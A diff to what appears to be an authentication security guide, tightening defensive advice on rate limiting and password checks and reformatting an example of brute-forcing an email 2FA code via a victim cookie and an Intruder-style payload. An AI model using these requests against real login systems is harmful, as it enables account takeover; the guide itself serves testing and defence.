@@ -43,8 +43,8 @@ Codes sent by email are a weak second factor: they only prove access to the mail
 
 1. Send credentials over HTTPS only, and do not expose usernames or emails.
 2. Return **the same message, status code and timing** whether the user exists or not. For the timing, verify a dummy hash when the user does not exist.
-3. Limit attempts **per IP and per account**, using the real connection IP, not a client header. Add a CAPTCHA after a threshold.
-4. Check password strength with a tool such as `zxcvbn` instead of composition rules.
+3. Limit attempts **per IP and per account**, using the connection IP. Accept `X-Forwarded-For` only from your own proxies. Add a CAPTCHA after a threshold.
+4. Check password strength with a tool such as `zxcvbn` instead of composition rules, and reject passwords found in known leaks.
 5. Generate remember-me and reset tokens at random, with high entropy, and store only their hash. Reset tokens must be short-lived and single-use, and be validated again when the form is submitted. Rotate remember-me tokens on each use.
 6. Take the account from the server-side session in every step, never from a parameter or cookie the client can edit.
 7. Prefer passkeys or FIDO2 security keys, which resist phishing, then authenticator apps. Invalidate the login after a few wrong codes.
@@ -154,9 +154,14 @@ First make the server generate a code for the victim, then brute-force it:
 
 ```http
 GET /login/verify HTTP/1.1
+Host: TARGET
 Cookie: verify=VICTIM; session=SESSION
+```
 
+```http
 POST /login/verify HTTP/1.1
+Host: TARGET
+Content-Type: application/x-www-form-urlencoded
 Cookie: verify=VICTIM; session=SESSION
 
 mfa-code=§0000§
